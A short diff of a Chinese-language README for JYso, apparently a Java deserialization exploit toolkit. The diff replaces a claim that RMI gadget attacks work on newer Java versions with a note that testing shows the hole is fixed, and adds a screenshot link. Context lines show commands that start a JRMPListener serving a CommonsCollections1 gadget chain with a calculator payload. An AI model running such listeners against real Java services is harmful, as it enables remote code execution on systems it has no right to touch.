@@ -67,7 +67,10 @@ java -jar JYso-[version].jar -j -i 127.0.0.1
 java -cp JYso-[version].jar com.qi4l.Jyso.exploit.JRMPListener 1099 -g CommonsCollections1 -p calc
 ```
 
-即可高版本下rmi打gadgat
+实测下来修复了
+
+![image](https://github.com/user-attachments/assets/97d335ec-2812-4713-92a4-14ee5e5d5d83)
+
 
 # onlyref
 
